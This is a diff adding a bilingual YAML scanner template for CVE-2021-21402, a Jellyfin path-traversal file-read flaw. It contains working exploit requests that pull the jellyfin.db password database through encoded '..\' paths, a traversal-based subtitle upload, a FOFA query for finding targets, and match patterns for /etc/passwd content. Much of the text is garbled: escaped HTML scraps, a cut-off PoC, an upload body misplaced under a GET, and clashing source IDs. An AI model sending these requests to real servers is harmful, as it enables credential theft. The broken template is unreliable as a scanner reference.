@@ -1,0 +1,149 @@
+Id:
+VulnIde: 'vuln-Tss-6255'
+Name: 'CVE-2021-21402  Jellyfin 任意文件读取'
+CVEId: 'CVE-2021-21402'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/Images/Ratings/..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5c..%5ctemp/filename'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3EPOC5：%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EPOST /Videos/d7634eb0064cce760f3f0bf8282c16cd/Subtitles HTTP/1.1
+      ...
+      X-Emby-Authorization: MediaBrowser DeviceId="...", Version="10.7.0", Token="..."
+      ...
+      {"language":".\\..\\","format":".\\..\\test.bin","isForced":false,"data":"base64 encoded data"}
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3E原文:%3C/strong%3E%3C/p%3E
+      %3Cp%3E%3Ca href="https://securitylab.github.com/advisories/GHSL-2021-050-jellyfin/"%3Ehttps://securitylab.github.com/advisories/GHSL-2021-050-jellyfin/%3C/a%3E%3C/p%3E
+      > 本文由 [简悦 SimpRead](http://ksria.com/simpread/) 转码， 原文地址 [mp.weixin.qq.com](https://mp.weixin.qq.com/s/v4i4FQXFbIdIau3qAXyRXQ)
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/Audio/anything/hls/..%5Cdata%5Cjellyfin.db/stream.mp3/'
+    Headers: |-
+      accept: application/json
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+      Referer: http://x.x.x.x/web/index.html
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: GET
+    Url: '/Videos/anything/hls/..%5Cdata%5Cjellyfin.db/stream.m3u8/?api_key=4c5750626da14b0a804977b09bf3d8f7'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-21402  Jellyfin 任意文件读取
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/v4i4FQXFbIdIau3qAXyRXQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EFOFA：title="Jellyfin"
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3E影响版本：%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ejellyfin<=10.7.0
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3EPOC1：从服务器下载带有密码的 jellyfin.db：%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /Audio/anything/hls/..%5Cdata%5Cjellyfin.db/stream.mp3/ HTTP/1.1
+  Host: x.x.x.x
+  accept: application/json
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+  Referer: http://x.x.x.x/web/index.html
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Connection: close
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719681387486264.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E%3Cstrong%3EPOC2:%3C/strong%3E%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3EGET /Videos/anything/hls/m/..%5Cdata%5Cjellyfin.db HTTP/1.1
+  %3C/pre%3E
+  %3Cp%3E%3Cstrong%3EPOC3:%3C/strong%3E%3C/p%3E
+  %3Cpre class=
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-12276）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112276
+  https://mp.weixin.qq.com/s/v4i4FQXFbIdIau3qAXyRXQ
+  https://securitylab.github.com/advisories/GHSL-2021-050-jellyfin/
+  https://securitylab.github.com/advisories/GHSL-2021-050-jellyfin/%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 3
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-21402  Jellyfin 任意文件读取
+    Description: |
+      【语料描述】CVE-2021-21402  Jellyfin 任意文件读取
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/v4i4FQXFbIdIau3qAXyRXQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EFOFA：title="Jellyfin"
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3E影响版本：%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ejellyfin<=10.7.0
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3EPOC1：从服务器下载带有密码的 jellyfin.db：%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /Audio/anything/hls/..%5Cdata%5Cjellyfin.db/stream.mp3/ HTTP/1.1
+      Host: x.x.x.x
+      accept: application/json
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/89.0.4389.114 Safari/537.36
+      Referer: http://x.x.x.x/web/index.html
+      Accept-Encoding: gzip, deflate
+      Accept-Language: zh-CN,zh;q=0.9
+      Connection: close
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719681387486264.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cstrong%3EPOC2:%3C/strong%3E%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3EGET /Videos/anything/hls/m/..%5Cdata%5Cjellyfin.db HTTP/1.1
+      %3C/pre%3E
+      %3Cp%3E%3Cstrong%3EPOC3:%3C/strong%3E%3C/p%3E
+      %3Cpre class=
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-12276）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-12276)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-12276). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
